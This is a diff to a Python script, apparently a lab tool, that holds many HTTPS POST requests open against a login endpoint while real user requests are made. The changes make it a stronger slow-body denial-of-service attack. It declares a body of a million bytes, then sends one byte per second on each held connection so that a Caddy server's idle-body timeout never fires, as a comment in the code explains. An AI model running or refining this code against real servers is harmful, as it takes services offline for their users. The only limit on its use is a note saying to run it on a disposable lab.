@@ -5,6 +5,7 @@ Only on a disposable lab.
 
 Usage, as root: cancel.py [SECONDS] [BROWSERS]
 """
+from contextlib import suppress
 from http.client import HTTPException, HTTPSConnection
 import json
 from pathlib import Path
@@ -76,7 +77,7 @@ def half():
     connection = Lab(host, timeout=GIVE_UP)
     connection.connect()
     connection.sock.sendall(f"POST {PATH} HTTP/1.1\r\nHost: {config['LOGIN']}\r\nContent-Type: application/json\r\n"
-                            "Content-Length: 1000\r\n\r\n{".encode())
+                            "Content-Length: 1000000\r\n\r\n{".encode())
     return connection
 
 
@@ -100,6 +101,10 @@ for thread in threads:
 while time.monotonic() < end:
     threads.append(Thread(target=person))
     threads[-1].start()
+    for connection in halves:
+        # Caddy 2.11.9 closes a body that stops arriving for a minute. One that goes on slowly is worse.
+        with suppress(OSError):
+            connection.sock.sendall(b" ")
     time.sleep(1)
 held = sum(waiting(connection) for connection in halves)
 for thread in threads:
